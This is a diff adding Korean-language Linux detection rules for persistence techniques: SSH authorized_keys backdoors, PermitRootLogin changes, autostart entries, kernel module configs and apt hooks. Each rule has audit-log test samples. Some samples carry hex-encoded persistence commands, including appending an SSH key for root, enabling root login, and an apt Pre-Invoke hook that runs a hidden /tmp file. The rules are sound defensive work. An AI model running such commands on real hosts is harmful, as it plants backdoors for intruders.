+  description: www-data 같은 웹 서버 계정이 SSH 공개키 허용 목록 파일을 만들거나 고쳤다. 웹 해킹 뒤 SSH 로 계속 들어오기 위한 뒷문 설치다.
+  level: high
+  tags: [attack.persistence, attack.t1098.004]
+  logsource: {product: linux, category: file_event}
+  detection:
+    sel:
+      TargetFilename|endswith: [/authorized_keys, /authorized_keys2]
+      User: ['33', '48', www-data, apache, nginx, httpd, lighttpd]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706518.074:8074): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8074 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm="php-fpm8.1" exe="/usr/sbin/php-fpm8.1" key="watch"
+        type=CWD msg=audit(1764706518.074:8074): cwd="/var/www/html"
+        type=PATH msg=audit(1764706518.074:8074): item=0 name="/var/www/.ssh/" inode=300 dev=08:01 mode=040755 ouid=33 ogid=33 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706518.074:8074): item=1 name="/var/www/.ssh/authorized_keys" inode=301 dev=08:01 mode=0100644 ouid=33 ogid=33 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706518.074:8074):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706525.075:8075): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8075 auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts0 ses=4 comm="vim.basic" exe="/usr/bin/vim.basic" key="watch"
+        type=CWD msg=audit(1764706525.075:8075): cwd="/root"
+        type=PATH msg=audit(1764706525.075:8075): item=0 name="/home/alice/.ssh/" inode=300 dev=08:01 mode=040755 ouid=1000 ogid=1000 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706525.075:8075): item=1 name="/home/alice/.ssh/authorized_keys" inode=301 dev=08:01 mode=0100644 ouid=1000 ogid=1000 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706525.075:8075):
+- key: lnx-root-authorized-keys-append-cmd
+  title: 명령으로 root 계정 SSH 허용 키 추가
+  description: echo 등으로 /root/.ssh/authorized_keys 에 공개키를 덧붙였다. 공격자가 root 로 언제든 다시 접속할 수 있게 하는 전형적인 뒷문이다.
+  level: medium
+  tags: [attack.persistence, attack.t1098.004]
+  falsepositives: [관리자가 새 관리자 키를 등록하는 경우 (변경 관리 기록과 대조)]
+  detection:
+    sel: {CommandLine|contains: /root/.ssh/authorized_keys}
+    sel_w:
+      CommandLine|contains: ['>>', '> /root', 'tee ']
+    condition: sel and sel_w
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706532.076:8076): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8076 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706532.076:8076): argc=3 a0="sh" a1="-c" a2=6563686F20277373682D65643235353139204141414143334E7A6143316C5A4449314E54453541414141496578616D706C65207827203E3E202F726F6F742F2E7373682F617574686F72697A65645F6B657973
+        type=CWD msg=audit(1764706532.076:8076): cwd="/root"
+        type=PATH msg=audit(1764706532.076:8076): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706532.076:8076):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706539.077:8077): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8077 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="cat" exe="/usr/bin/cat" key="exec"
+        type=EXECVE msg=audit(1764706539.077:8077): argc=2 a0="cat" a1="/root/.ssh/authorized_keys"
+        type=CWD msg=audit(1764706539.077:8077): cwd="/root"
+        type=PATH msg=audit(1764706539.077:8077): item=0 name="/usr/bin/cat" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706539.077:8077):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706546.078:8078): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8078 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="chmod" exe="/usr/bin/chmod" key="exec"
+        type=EXECVE msg=audit(1764706546.078:8078): argc=3 a0="chmod" a1="600" a2="/root/.ssh/authorized_keys"
+        type=CWD msg=audit(1764706546.078:8078): cwd="/root"
+        type=PATH msg=audit(1764706546.078:8078): item=0 name="/usr/bin/chmod" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706546.078:8078):
+- key: lnx-sshd-config-permit-root
+  title: SSH 설정을 root 로그인 허용으로 변경
+  description: sed·echo 로 sshd_config 의 PermitRootLogin 을 yes 로 바꾸거나 비밀번호 로그인을 켰다. 침입자가 root 로 바로 다시 들어올 길을 만드는 것이다.
+  level: high
+  tags: [attack.persistence, attack.defense_evasion, attack.t1556]
+  detection:
+    sel: {CommandLine|contains: sshd_config}
+    sel_v: {CommandLine|re: 'PermitRootLogin[ =]yes(?!.*PermitRootLogin)|PermitEmptyPasswords[ =]yes(?!.*PermitEmptyPasswords)'}
+    sel_w:
+      CommandLine|contains: [sed -i, '>>', 'tee ']
+    condition: all of sel*
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/sed -i s/PermitRootLogin no/PermitRootLogin yes/ /etc/ssh/sshd_config'}
+    - audit: |-
+        type=SYSCALL msg=audit(1764706553.079:8079): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8079 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706553.079:8079): argc=3 a0="sh" a1="-c" a2=6563686F20275065726D6974526F6F744C6F67696E2079657327203E3E202F6574632F7373682F737368645F636F6E666967
+        type=CWD msg=audit(1764706553.079:8079): cwd="/root"
+        type=PATH msg=audit(1764706553.079:8079): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706553.079:8079):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706560.080:8080): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8080 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706560.080:8080): argc=3 a0="sh" a1="-c" a2=6772657020275065726D6974526F6F744C6F67696E2079657327202F6574632F7373682F737368645F636F6E666967
+        type=CWD msg=audit(1764706560.080:8080): cwd="/root"
+        type=PATH msg=audit(1764706560.080:8080): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706560.080:8080):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/sed -i s/PermitRootLogin yes/PermitRootLogin no/ /etc/ssh/sshd_config'}
+- key: lnx-xdg-autostart-write
+  title: 데스크톱 자동 시작(autostart) 항목 생성
+  description: 로그인 때 자동 실행되는 .config/autostart 또는 /etc/xdg/autostart 에 .desktop 파일이 생겼다. 리눅스 PC에서 악성 프로그램을 자동 실행하는 방법이다.
+  level: medium
+  tags: [attack.persistence, attack.t1547.013]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [사용자가 메신저 등을 자동 시작으로 등록]
+  detection:
+    sel:
+    - {TargetFilename|contains: /.config/autostart/}
+    - {TargetFilename|startswith: /etc/xdg/autostart/}
+    sel_ext: {TargetFilename|endswith: .desktop}
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman, /gnome-session-properties, /gnome-tweaks]
+    condition: sel and sel_ext and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706567.081:8081): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8081 auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="watch"
+        type=CWD msg=audit(1764706567.081:8081): cwd="/root"
+        type=PATH msg=audit(1764706567.081:8081): item=0 name="/home/alice/.config/autostart/" inode=300 dev=08:01 mode=040755 ouid=1000 ogid=1000 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706567.081:8081): item=1 name="/home/alice/.config/autostart/update.desktop" inode=301 dev=08:01 mode=0100644 ouid=1000 ogid=1000 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706567.081:8081):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706574.082:8082): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8082 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706574.082:8082): cwd="/root"
+        type=PATH msg=audit(1764706574.082:8082): item=0 name="/etc/xdg/autostart/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706574.082:8082): item=1 name="/etc/xdg/autostart/nm-applet.desktop" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706574.082:8082):
+- key: lnx-modules-load-conf-write
+  title: 부팅 시 자동 로드할 커널 모듈 목록 수정
+  description: /etc/modules 또는 /etc/modules-load.d 를 패키지 관리자·편집기가 아닌 프로그램이 썼다. 커널 루트킷을 부팅 때마다 자동으로 올리려는 시도일 수 있다.
+  level: medium
+  tags: [attack.persistence, attack.t1547.006]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [드라이버 설치 스크립트]
+  detection:
+    sel:
+    - TargetFilename|startswith: [/etc/modules-load.d/, /etc/modprobe.d/]
+    - {TargetFilename: /etc/modules}
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman, /vim, /vi, /vim.basic, /vim.tiny, /nvim, /nano,
+        /emacs, /mcedit, /sudo]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706581.083:8083): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8083 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706581.083:8083): cwd="/root"
+        type=PATH msg=audit(1764706581.083:8083): item=0 name="/etc/modules-load.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706581.083:8083): item=1 name="/etc/modules-load.d/net.conf" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706581.083:8083):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706588.084:8084): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8084 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706588.084:8084): cwd="/root"
+        type=PATH msg=audit(1764706588.084:8084): item=0 name="/etc/modprobe.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706588.084:8084): item=1 name="/etc/modprobe.d/blacklist.conf" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706588.084:8084):
+- key: lnx-apt-hook-write
+  title: apt 실행 훅 설정을 패키지 관리자 밖에서 추가
+  description: /etc/apt/apt.conf.d 에 패키지 관리자가 아닌 프로그램이 설정을 넣었다. APT::Update::Pre-Invoke 같은 훅으로 apt 를 쓸 때마다 root 권한 명령이 실행되게 할 수 있다.
+  level: medium
+  tags: [attack.persistence, attack.t1546.016]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [프록시 설정 등을 넣는 관리 스크립트]
+  detection:
+    sel: {TargetFilename|startswith: /etc/apt/apt.conf.d/}
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman, /vim, /vi, /vim.basic, /vim.tiny, /nvim, /nano,
+        /emacs, /mcedit, /sudo, /apt-config, /ucf]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706595.085:8085): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8085 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706595.085:8085): cwd="/root"
+        type=PATH msg=audit(1764706595.085:8085): item=0 name="/etc/apt/apt.conf.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706595.085:8085): item=1 name="/etc/apt/apt.conf.d/00update" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706595.085:8085):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706602.086:8086): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8086 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706602.086:8086): cwd="/root"
+        type=PATH msg=audit(1764706602.086:8086): item=0 name="/etc/apt/apt.conf.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706602.086:8086): item=1 name="/etc/apt/apt.conf.d/20auto-upgrades" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706602.086:8086):
+- key: lnx-apt-hook-invoke-cmd
+  title: apt 훅(Pre/Post-Invoke)에 셸 명령 등록
+  description: echo 등으로 APT::Update::Pre-Invoke·Post-Invoke 설정을 써 넣었다. 관리자가 apt update 를 할 때마다 공격자 명령이 root 로 실행된다.
+  level: high
+  tags: [attack.persistence, attack.t1546.016]
+  detection:
+    sel:
+      CommandLine|contains: [Pre-Invoke, Post-Invoke]
+    sel_w:
+      CommandLine|contains: ['>', 'tee ']
+    condition: sel and sel_w
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706609.087:8087): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8087 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706609.087:8087): argc=3 a0="sh" a1="-c" a2=6563686F20274150543A3A5570646174653A3A5072652D496E766F6B65207B226E6F687570202F746D702F2E612026227D3B27203E202F6574632F6170742F6170742E636F6E662E642F303075
+        type=CWD msg=audit(1764706609.087:8087): cwd="/root"
+        type=PATH msg=audit(1764706609.087:8087): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706609.087:8087):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706616.088:8088): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8088 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706616.088:8088): argc=3 a0="sh" a1="-c" a2=6170742D636F6E6669672064756D70207C206772657020496E766F6B65
+        type=CWD msg=audit(1764706616.088:8088): cwd="/root"
+        type=PATH msg=audit(1764706616.088:8088): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706616.088:8088):
